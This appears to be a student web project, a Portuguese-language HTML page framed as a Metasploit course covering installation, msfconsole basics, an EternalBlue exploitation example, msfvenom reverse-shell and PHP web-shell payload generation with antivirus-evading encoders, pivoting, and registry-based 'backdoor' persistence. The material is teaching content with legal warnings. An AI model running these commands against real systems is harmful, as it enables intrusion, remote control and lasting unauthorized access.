@@ -1,0 +1,510 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link rel="stylesheet" href="style.css">
+  <title>Metasploit</title>
+</head>
+<body data-theme="dark">
+     
+    
+   <!-- Banner -->
+  <section class="banner">
+    <div class="logo-container">
+      <svg class="logo-svg" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+        <!-- seu SVG do logo -->
+          <defs>
+                    <linearGradient id="logoGradient" x1="0%" y1="0%" x2="100%" y2="100%">
+                        <stop offset="0%" style="stop-color:var(--accent-color);stop-opacity:1" />
+                        <stop offset="100%" style="stop-color:var(--accent-hover);stop-opacity:1" />
+                    </linearGradient>
+                </defs>
+                <circle cx="50" cy="50" r="45" fill="none" stroke="url(#logoGradient)" stroke-width="3"/>
+                <polygon points="30,25 70,25 85,50 70,75 30,75 15,50" fill="url(#logoGradient)" opacity="0.8"/>
+                <circle cx="50" cy="50" r="15" fill="var(--bg-primary)" stroke="url(#logoGradient)" stroke-width="2"/>
+                <text x="50" y="55" text-anchor="middle" fill="var(--accent-color)" font-size="12" font-weight="bold">M</text>
+      </svg>
+    </div>
+    <h1 class="banner-title">METASPLOIT</h1>
+    <p class="banner-subtitle">Segurança e Tecnologia Avançada</p>
+  </section>
+
+
+
+  <header>
+    <nav class="navbar">
+      <a href="index.html" class="logo">Meta<span>sploit</span></a>
+      <div style="display:flex;align-items:center;">
+        <ul>
+          <li><a href="index.html">Home</a></li>
+          <li><a href="sobre.html">Sobre</a></li>
+          <li><a href="curso.html" class="active">Curso</a></li>
+          <li><a href="contato.html">Contato</a></li>
+        </ul>
+        <button class="theme-toggle" onclick="toggleTheme()">🌓 Tema</button>
+      </div>
+    </nav>
+  </header>
+
+  <main>
+<h2 class="page-title">Metasploit Unleashed - Curso Completo</h2>
+            
+            <!-- Navegação do curso -->
+            <div class="course-nav">
+                <button class="nav-btn active" onclick="showCourseSection('intro')">Introdução</button>
+                <button class="nav-btn" onclick="showCourseSection('install')">Instalação</button>
+                <button class="nav-btn" onclick="showCourseSection('basics')">Fundamentos</button>
+                <button class="nav-btn" onclick="showCourseSection('exploits')">Exploits</button>
+                <button class="nav-btn" onclick="showCourseSection('payloads')">Payloads</button>
+                <button class="nav-btn" onclick="showCourseSection('advanced')">Avançado</button>
+            </div>
+
+            <!-- Seção Introdução -->
+            <div id="intro-section" class="course-section">
+                <div class="course-content">
+                    <h3>🎯 Introdução ao Metasploit Framework</h3>
+                    
+                    <div class="info-box">
+                        <h4>O que é o Metasploit?</h4>
+                        <p>O Metasploit Framework é uma plataforma de desenvolvimento e execução de código de exploit contra máquinas remotas. É uma das ferramentas mais populares para testes de penetração e desenvolvimento de exploits.</p>
+                    </div>
+
+                    <div class="diagram-container">
+                        <svg viewBox="0 0 800 400" class="course-diagram">
+                            <defs>
+                                <linearGradient id="grad1" x1="0%" y1="0%" x2="100%" y2="0%">
+                                    <stop offset="0%" style="stop-color:var(--accent-color);stop-opacity:1" />
+                                    <stop offset="100%" style="stop-color:var(--accent-hover);stop-opacity:1" />
+                                </linearGradient>
+                            </defs>
+                            
+                            <!-- Atacante -->
+                            <rect x="50" y="150" width="120" height="80" rx="10" fill="var(--bg-secondary)" stroke="var(--accent-color)" stroke-width="2"/>
+                            <text x="110" y="175" text-anchor="middle" fill="var(--text-primary)" font-size="12">Atacante</text>
+                            <text x="110" y="195" text-anchor="middle" fill="var(--accent-color)" font-size="14" font-weight="bold">Metasploit</text>
+                            <text x="110" y="215" text-anchor="middle" fill="var(--text-secondary)" font-size="10">Framework</text>
+                            
+                            <!-- Seta -->
+                            <path d="M 180 190 L 280 190" stroke="var(--accent-color)" stroke-width="3" marker-end="url(#arrowhead)"/>
+                            <text x="230" y="180" text-anchor="middle" fill="var(--accent-color)" font-size="12">Exploit</text>
+                            
+                            <!-- Alvo -->
+                            <rect x="300" y="150" width="120" height="80" rx="10" fill="var(--bg-secondary)" stroke="#ff4444" stroke-width="2"/>
+                            <text x="360" y="175" text-anchor="middle" fill="var(--text-primary)" font-size="12">Sistema Alvo</text>
+                            <text x="360" y="195" text-anchor="middle" fill="#ff4444" font-size="14" font-weight="bold">Vulnerável</text>
+                            
+                            <!-- Payload -->
+                            <rect x="500" y="150" width="120" height="80" rx="10" fill="var(--bg-secondary)" stroke="var(--accent-color)" stroke-width="2"/>
+                            <text x="560" y="175" text-anchor="middle" fill="var(--text-primary)" font-size="12">Payload</text>
+                            <text x="560" y="195" text-anchor="middle" fill="var(--accent-color)" font-size="14" font-weight="bold">Executado</text>
+                            
+                            <!-- Seta 2 -->
+                            <path d="M 430 190 L 490 190" stroke="var(--accent-color)" stroke-width="3" marker-end="url(#arrowhead)"/>
+                            
+                            <defs>
+                                <marker id="arrowhead" markerWidth="10" markerHeight="7" refX="9" refY="3.5" orient="auto">
+                                    <polygon points="0 0, 10 3.5, 0 7" fill="var(--accent-color)" />
+                                </marker>
+                            </defs>
+                        </svg>
+                    </div>
+
+                    <div class="feature-grid">
+                        <div class="feature-card">
+                            <h4>🔍 Reconhecimento</h4>
+                            <p>Identificação de alvos e coleta de informações sobre sistemas e serviços.</p>
+                        </div>
+                        <div class="feature-card">
+                            <h4>⚡ Exploração</h4>
+                            <p>Execução de exploits para comprometer sistemas vulneráveis.</p>
+                        </div>
+                        <div class="feature-card">
+                            <h4>🎯 Pós-Exploração</h4>
+                            <p>Manutenção de acesso e coleta de informações do sistema comprometido.</p>
+                        </div>
+                    </div>
+
+                    <div class="warning-box">
+                        <h4>⚠️ Aviso Legal</h4>
+                        <p>Este curso é destinado apenas para fins educacionais e testes autorizados. O uso inadequado dessas ferramentas pode ser ilegal. Sempre obtenha permissão antes de testar sistemas que não sejam seus.</p>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Seção Instalação -->
+            <div id="install-section" class="course-section" style="display: none;">
+                <div class="course-content">
+                    <h3>💿 Instalação do Metasploit</h3>
+                    
+                    <div class="install-options">
+                        <div class="install-card">
+                            <h4>🐧 Linux (Recomendado)</h4>
+                            <div class="code-block">
+                                <code>
+# Ubuntu/Debian<br>
+curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall<br>
+chmod 755 msfinstall<br>
+./msfinstall
+                                </code>
+                            </div>
+                        </div>
+                        
+                        <div class="install-card">
+                            <h4>🪟 Windows</h4>
+                            <p>Baixe o instalador oficial do site da Rapid7 ou use o Windows Subsystem for Linux (WSL).</p>
+                            <div class="code-block">
+                                <code>
+# Via WSL<br>
+wsl --install<br>
+# Depois siga os passos do Linux
+                                </code>
+                            </div>
+                        </div>
+                        
+                        <div class="install-card">
+                            <h4>🍎 macOS</h4>
+                            <div class="code-block">
+                                <code>
+# Via Homebrew<br>
+brew install metasploit
+                                </code>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="step-guide">
+                        <h4>Verificando a Instalação</h4>
+                        <ol>
+                            <li>Abra o terminal</li>
+                            <li>Digite: <code>msfconsole</code></li>
+                            <li>Aguarde o carregamento do framework</li>
+                            <li>Você verá o prompt: <code>msf6 ></code></li>
+                        </ol>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Seção Fundamentos -->
+            <div id="basics-section" class="course-section" style="display: none;">
+                <div class="course-content">
+                    <h3>📚 Fundamentos do Metasploit</h3>
+                    
+                    <div class="concept-box">
+                        <h4>Conceitos Principais</h4>
+                        <div class="concept-grid">
+                            <div class="concept-item">
+                                <strong>Exploit:</strong> Código que aproveita uma vulnerabilidade
+                            </div>
+                            <div class="concept-item">
+                                <strong>Payload:</strong> Código executado após exploração bem-sucedida
+                            </div>
+                            <div class="concept-item">
+                                <strong>Auxiliary:</strong> Módulos para tarefas como scanning
+                            </div>
+                            <div class="concept-item">
+                                <strong>Encoder:</strong> Modifica payloads para evitar detecção
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="command-section">
+                        <h4>Comandos Básicos</h4>
+                        <div class="command-list">
+                            <div class="command-item">
+                                <code>help</code>
+                                <span>Mostra lista de comandos disponíveis</span>
+                            </div>
+                            <div class="command-item">
+                                <code>search [termo]</code>
+                                <span>Busca por exploits, payloads ou auxiliares</span>
+                            </div>
+                            <div class="command-item">
+                                <code>use [módulo]</code>
+                                <span>Seleciona um módulo para uso</span>
+                            </div>
+                            <div class="command-item">
+                                <code>show options</code>
+                                <span>Exibe opções do módulo atual</span>
+                            </div>
+                            <div class="command-item">
+                                <code>set [opção] [valor]</code>
+                                <span>Define valor para uma opção</span>
+                            </div>
+                            <div class="command-item">
+                                <code>exploit</code> ou <code>run</code>
+                                <span>Executa o módulo configurado</span>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="example-box">
+                        <h4>Exemplo Prático</h4>
+                        <div class="code-block">
+                            <code>
+msf6 > search ms17-010<br>
+msf6 > use exploit/windows/smb/ms17_010_eternalblue<br>
+msf6 exploit(windows/smb/ms17_010_eternalblue) > show options<br>
+msf6 exploit(windows/smb/ms17_010_eternalblue) > set RHOSTS 192.168.1.100<br>
+msf6 exploit(windows/smb/ms17_010_eternalblue) > set LHOST 192.168.1.50<br>
+msf6 exploit(windows/smb/ms17_010_eternalblue) > exploit
+                            </code>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Seção Exploits -->
+            <div id="exploits-section" class="course-section" style="display: none;">
+                <div class="course-content">
+                    <h3>💥 Trabalhando com Exploits</h3>
+                    
+                    <div class="exploit-types">
+                        <h4>Tipos de Exploits</h4>
+                        <div class="type-grid">
+                            <div class="type-card">
+                                <h5>🌐 Web Application</h5>
+                                <p>Exploits para aplicações web (SQL injection, XSS, etc.)</p>
+                            </div>
+                            <div class="type-card">
+                                <h5>🖥️ Windows</h5>
+                                <p>Exploits específicos para sistemas Windows</p>
+                            </div>
+                            <div class="type-card">
+                                <h5>🐧 Linux</h5>
+                                <p>Exploits para sistemas baseados em Linux</p>
+                            </div>
+                            <div class="type-card">
+                                <h5>📱 Mobile</h5>
+                                <p>Exploits para dispositivos móveis</p>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="popular-exploits">
+                        <h4>Exploits Populares</h4>
+                        <div class="exploit-list">
+                            <div class="exploit-item">
+                                <strong>MS17-010 (EternalBlue)</strong>
+                                <p>Vulnerabilidade no protocolo SMB do Windows</p>
+                                <code>exploit/windows/smb/ms17_010_eternalblue</code>
+                            </div>
+                            <div class="exploit-item">
+                                <strong>Apache Struts2</strong>
+                                <p>Execução remota de código via OGNL</p>
+                                <code>exploit/multi/http/struts2_content_type_ognl</code>
+                            </div>
+                            <div class="exploit-item">
+                                <strong>Shellshock</strong>
+                                <p>Vulnerabilidade no Bash shell</p>
+                                <code>exploit/multi/http/apache_mod_cgi_bash_env_exec</code>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="workflow-diagram">
+                        <h4>Fluxo de Trabalho com Exploits</h4>
+                        <svg viewBox="0 0 800 300" class="workflow-svg">
+                            <rect x="50" y="100" width="100" height="60" rx="5" fill="var(--bg-secondary)" stroke="var(--accent-color)" stroke-width="2"/>
+                            <text x="100" y="135" text-anchor="middle" fill="var(--text-primary)" font-size="12">1. Buscar</text>
+                            
+                            <path d="M 160 130 L 200 130" stroke="var(--accent-color)" stroke-width="2" marker-end="url(#arrow)"/>
+                            
+                            <rect x="210" y="100" width="100" height="60" rx="5" fill="var(--bg-secondary)" stroke="var(--accent-color)" stroke-width="2"/>
+                            <text x="260" y="135" text-anchor="middle" fill="var(--text-primary)" font-size="12">2. Selecionar</text>
+                            
+                            <path d="M 320 130 L 360 130" stroke="var(--accent-color)" stroke-width="2" marker-end="url(#arrow)"/>
+                            
+                            <rect x="370" y="100" width="100" height="60" rx="5" fill="var(--bg-secondary)" stroke="var(--accent-color)" stroke-width="2"/>
+                            <text x="420" y="135" text-anchor="middle" fill="var(--text-primary)" font-size="12">3. Configurar</text>
+                            
+                            <path d="M 480 130 L 520 130" stroke="var(--accent-color)" stroke-width="2" marker-end="url(#arrow)"/>
+                            
+                            <rect x="530" y="100" width="100" height="60" rx="5" fill="var(--bg-secondary)" stroke="var(--accent-color)" stroke-width="2"/>
+                            <text x="580" y="135" text-anchor="middle" fill="var(--text-primary)" font-size="12">4. Executar</text>
+                            
+                            <defs>
+                                <marker id="arrow" markerWidth="10" markerHeight="7" refX="9" refY="3.5" orient="auto">
+                                    <polygon points="0 0, 10 3.5, 0 7" fill="var(--accent-color)" />
+                                </marker>
+                            </defs>
+                        </svg>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Seção Payloads -->
+            <div id="payloads-section" class="course-section" style="display: none;">
+                <div class="course-content">
+                    <h3>🎯 Payloads e Shells</h3>
+                    
+                    <div class="payload-types">
+                        <h4>Tipos de Payloads</h4>
+                        <div class="payload-grid">
+                            <div class="payload-card">
+                                <h5>🔄 Reverse Shell</h5>
+                                <p>O alvo conecta de volta ao atacante</p>
+                                <code>windows/meterpreter/reverse_tcp</code>
+                            </div>
+                            <div class="payload-card">
+                                <h5>📞 Bind Shell</h5>
+                                <p>O alvo abre uma porta para conexão</p>
+                                <code>windows/meterpreter/bind_tcp</code>
+                            </div>
+                            <div class="payload-card">
+                                <h5>📝 Execute Command</h5>
+                                <p>Executa um comando específico</p>
+                                <code>windows/exec</code>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="meterpreter-section">
+                        <h4>🤖 Meterpreter</h4>
+                        <p>O Meterpreter é um payload avançado que fornece uma interface interativa para controle do sistema comprometido.</p>
+                        
+                        <div class="meterpreter-commands">
+                            <h5>Comandos Essenciais do Meterpreter</h5>
+                            <div class="command-grid">
+                                <div class="cmd-item">
+                                    <code>sysinfo</code>
+                                    <span>Informações do sistema</span>
+                                </div>
+                                <div class="cmd-item">
+                                    <code>getuid</code>
+                                    <span>Usuário atual</span>
+                                </div>
+                                <div class="cmd-item">
+                                    <code>ps</code>
+                                    <span>Lista processos</span>
+                                </div>
+                                <div class="cmd-item">
+                                    <code>migrate [PID]</code>
+                                    <span>Migra para outro processo</span>
+                                </div>
+                                <div class="cmd-item">
+                                    <code>download [arquivo]</code>
+                                    <span>Baixa arquivo do alvo</span>
+                                </div>
+                                <div class="cmd-item">
+                                    <code>upload [arquivo]</code>
+                                    <span>Envia arquivo para o alvo</span>
+                                </div>
+                                <div class="cmd-item">
+                                    <code>screenshot</code>
+                                    <span>Captura tela</span>
+                                </div>
+                                <div class="cmd-item">
+                                    <code>keyscan_start</code>
+                                    <span>Inicia keylogger</span>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="payload-generation">
+                        <h4>Gerando Payloads Personalizados</h4>
+                        <div class="code-block">
+                            <code>
+# Gerar payload executável<br>
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f exe > payload.exe<br><br>
+
+# Gerar payload para web<br>
+msfvenom -p php/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f raw > shell.php<br><br>
+
+# Payload com encoder<br>
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -e x86/shikata_ga_nai -i 3 -f exe > encoded.exe
+                            </code>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Seção Avançado -->
+            <div id="advanced-section" class="course-section" style="display: none;">
+                <div class="course-content">
+                    <h3>🚀 Técnicas Avançadas</h3>
+                    
+                    <div class="advanced-topics">
+                        <div class="topic-card">
+                            <h4>🔄 Pivoting</h4>
+                            <p>Técnica para usar um sistema comprometido como ponte para atacar outros sistemas na rede interna.</p>
+                            <div class="code-block">
+                                <code>
+meterpreter > run autoroute -s 192.168.2.0/24<br>
+meterpreter > background<br>
+msf6 > use auxiliary/scanner/portscan/tcp<br>
+msf6 > set RHOSTS 192.168.2.1-254<br>
+msf6 > set THREADS 20<br>
+msf6 > run
+                                </code>
+                            </div>
+                        </div>
+
+                        <div class="topic-card">
+                            <h4>🎭 Evasão de Antivírus</h4>
+                            <p>Técnicas para contornar sistemas de detecção e antivírus.</p>
+                            <ul>
+                                <li>Uso de encoders múltiplos</li>
+                                <li>Payloads customizados</li>
+                                <li>Técnicas de ofuscação</li>
+                                <li>Injeção em processos legítimos</li>
+                            </ul>
+                        </div>
+
+                        <div class="topic-card">
+                            <h4>🔐 Persistência</h4>
+                            <p>Manter acesso ao sistema mesmo após reinicializações.</p>
+                            <div class="code-block">
+                                <code>
+meterpreter > run persistence -S -U -X -i 60 -p 4445 -r 192.168.1.50<br>
+meterpreter > run metsvc<br>
+meterpreter > reg setval -k HKLM\\software\\microsoft\\windows\\currentversion\\run -v backdoor -d 'C:\\windows\\system32\\backdoor.exe'
+                                </code>
+                            </div>
+                        </div>
+
+                        <div class="topic-card">
+                            <h4>📊 Pós-Exploração</h4>
+                            <p>Atividades realizadas após comprometer um sistema.</p>
+                            <ul>
+                                <li>Coleta de credenciais</li>
+                                <li>Escalação de privilégios</li>
+                                <li>Movimento lateral</li>
+                                <li>Exfiltração de dados</li>
+                            </ul>
+                        </div>
+                    </div>
+
+                    <div class="best-practices">
+                        <h4>🛡️ Melhores Práticas</h4>
+                        <div class="practice-list">
+                            <div class="practice-item">
+                                <strong>Sempre obtenha autorização:</strong> Nunca teste sistemas sem permissão explícita
+                            </div>
+                            <div class="practice-item">
+                                <strong>Documente tudo:</strong> Mantenha registros detalhados de suas atividades
+                            </div>
+                            <div class="practice-item">
+                                <strong>Use ambientes isolados:</strong> Pratique em laboratórios controlados
+                            </div>
+                            <div class="practice-item">
+                                <strong>Mantenha-se atualizado:</strong> Acompanhe novas vulnerabilidades e técnicas
+                            </div>
+                        </div>
+                    </div>
+                </div>
+  </main>
+
+  <footer>
+    <p><a href="#" onclick="scrollToTop()">Voltar ao início</a></p>
+    <p>Todos os direitos reservados &copy; 2024 - Metasploit</p>
+
+     <h3>TRABALHO: PROJETO_SOFTWARE - 4º Semestre — 2025
+      <br>TADs - Analise e Desenvolvimento de Sistemas</h3></br>
+
+      <h3>Diego Santos, Adilson Pedrosa , Felipe Gavia.</h3>
+  </footer>
+  <script src="script.js"></script>
+</body>
+</html>
